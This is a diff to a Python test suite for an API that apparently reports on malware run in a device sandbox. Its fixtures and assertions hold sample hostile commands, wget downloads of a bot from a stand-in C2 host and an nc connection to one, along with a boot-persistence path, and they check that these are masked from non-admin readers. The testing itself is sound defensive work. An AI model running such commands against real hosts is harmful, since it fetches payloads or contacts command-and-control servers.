@@ -27,9 +27,11 @@ GESTE = {"X-SBX-Geste": "1"}
 
 def test_gardes_explicites():
     gardes = {r.path: [d.call for d in r.dependant.dependencies] for r in main.app.routes if hasattr(r, "dependant")}
-    assert set(gardes) == {"/health", "/modeles", "/passages", "/passages/{ident}", "/passages/{ident}.zip", "/passer"}
+    assert set(gardes) == {"/health", "/modeles", "/passages", "/passages/{ident}", "/passages/{ident}.zip", "/passer",
+                           "/passages/{ident}/complet"}
     for p in ("/modeles", "/passages", "/passages/{ident}"):
         assert require_lecture in gardes[p] and require_jwt not in gardes[p]
+    assert require_jwt in gardes["/passages/{ident}/complet"]
     assert require_jwt in gardes["/passages/{ident}.zip"] and require_jwt in gardes["/passer"]
 
 
@@ -84,7 +86,11 @@ def passage_avec_ip(env):
         "compteurs": {"L4": 0, "L3": 0, "L2": 1, "L1": 0, "L0": 0}, "octets_sortis": None,
         "scenario": {"etapes": [{"n": 1, "commande": "wget http://192.168.1.1/bot", "sortie": "connect 192.168.1.1:80",
                                  "flux": [{"dest": "192.168.1.1", "port": 80}]}]},
-        "persistance": [{"chemin": "/etc/init.d/S99bot", "statut": "prouvee"}],
+        "persistance": [{"chemin": "/etc/init.d/S99bot", "survit": True, "persistance_prouvee": True}],
+        "persistance_statut": "evaluee",
+        "niveaux_extra": "wget http://c2.evil-botnet.ru/x",
+        "c2": [{"domaine": "c2.evil-botnet.ru"}], "c2_groupes": [{"signature": "irc"}],
+        "extraits": [{"texte": "secret"}], "textes": [{"chemin": "/tmp/x"}], "fichiers": [{"chemin": "/tmp/y"}],
         "contacts_groupes": [{"destinations": ["192.168.1.1", "2001:db8::1:2"]}]}))
     (d / "textes.zip").write_bytes(b"PKzip")
     return ID
@@ -99,6 +105,16 @@ def test_passer_depose_la_demande(client_admin, env):
     assert r.status_code == 200 and r.json() == {"etat": "demande"}
     assert json.loads((env / "run" / "demande-file").read_text()) == {
         "acteur": "admin", "modele": "camera-arm-openipc", "session": "s1"}
+    assert (env / "run" / "demande-file").stat().st_mode & 0o777 == 0o640
+
+
+def test_passer_demande_en_attente_409(client_admin, env):
+    corps = {"modele": "camera-arm-openipc", "session": "s1"}
+    assert client_admin.post("/passer", headers=GESTE, json=corps).status_code == 200
+    r = client_admin.post("/passer", headers=GESTE, json=dict(corps, session="s2"))
+    assert r.status_code == 409
+    assert json.loads((env / "run" / "demande-file").read_text())["session"] == "s1"
+    assert [p.name for p in (env / "run").iterdir()] == ["demande-file"]
 
 
 @pytest.mark.parametrize("corps", [
@@ -134,6 +150,25 @@ def test_passage_masque_les_adresses(client_lecture, passage_avec_ip):
     j = r.json()
     assert j["niveaux"][0]["niveau"] == "L2" and j["compteurs"]["L2"] == 1
     assert j["persistance"][0]["chemin"] == "/etc/init.d/S99bot" and j["zip"] is True
+    assert j["persistance"][0]["persistance_prouvee"] is True and j["persistance_statut"] == "evaluee"
+
+
+def test_liste_blanche(client_lecture, passage_avec_ip):
+    for url in (f"/passages/{passage_avec_ip}", "/passages"):
+        r = client_lecture.get(url)
+        for interdit in ("c2_groupes", "contacts_groupes", "extraits", "textes", "fichiers", "niveaux_extra",
+                         '"c2"', "evil-botnet", "http://", "secret", "/tmp/"):
+            assert interdit not in r.text, (url, interdit)
+    j = client_lecture.get(f"/passages/{passage_avec_ip}").json()
+    assert set(j) == {"id", "modele", "version", "arch", "debut", "fin", "duree", "erreur", "clone_detruit",
+                      "octets_sortis", "persistance_statut", "niveaux", "compteurs", "scenario", "persistance", "zip"}
+    assert j["scenario"]["etapes"][0]["commande"] == "wget <url>"
+    assert "flux" not in j["scenario"]["etapes"][0]
+
+
+def test_url_et_domaine_masques():
+    assert main._masque("wget http://1.2.3.4/a ; nc c2.evil.ru 23 ; cat libc.so") == \
+        "wget <url> ; nc <domaine> 23 ; cat libc.so"
 
 
 def test_identifiant_valide(client_lecture):
@@ -159,7 +194,7 @@ def test_fichiers_systeme():
     svc = (PKG / "systemd" / "secubox-devicelab-api.service").read_text()
     for x in ("User=secubox-devicelab", "ProtectSystem=strict", "ReadWritePaths=/run/secubox -/run/secubox-devicelab",
               "RestrictAddressFamilies=AF_UNIX", "UMask=0027", "ExecStartPre=+/bin/rm -f /run/secubox/devicelab.sock",
-              "chmod 660 /run/secubox/devicelab.sock", "--uds /run/secubox/devicelab.sock",
+              "chmod 660 /run/secubox/devicelab.sock", "-m 0750 /run/secubox-devicelab", "--uds /run/secubox/devicelab.sock",
               "AppArmorProfile=secubox-devicelab-api"):
         assert x in svc
     assert "RuntimeDirectory=secubox" not in svc and "--port" not in svc
@@ -172,3 +207,21 @@ def test_fichiers_systeme():
     assert menu["id"] == "devicelab" and menu["api"] == "/api/v1/devicelab/"
     espaces = json.loads((PKG.parent / "secubox-hub" / "espaces.json").read_text())
     assert "devicelab" in espaces.get("modules", espaces)
+
+
+def test_complet_admin_voit_les_domaines(client_admin, passage_avec_ip):
+    r = client_admin.get(f"/passages/{passage_avec_ip}/complet")
+    assert r.status_code == 200 and "c2.evil-botnet.ru" in r.text and "http://c2.evil-botnet.ru/x" in r.text
+    assert "192.168.1.1" not in r.text and "2001:db8" not in r.text
+    assert r.json()["c2"] == [{"domaine": "c2.evil-botnet.ru"}]
+
+
+def test_complet_refuse_au_lecteur(client_lecture, passage_avec_ip):
+    assert client_lecture.get(f"/passages/{passage_avec_ip}/complet").status_code == 401
+    assert "evil-botnet" not in client_lecture.get(f"/passages/{passage_avec_ip}").text
+
+
+def test_rapport_sur_disque_intact(client_admin, client_lecture, env, passage_avec_ip):
+    avant = (env / "passages" / passage_avec_ip / "rapport.json").read_bytes()
+    client_admin.get(f"/passages/{passage_avec_ip}/complet")
+    assert (env / "passages" / passage_avec_ip / "rapport.json").read_bytes() == avant
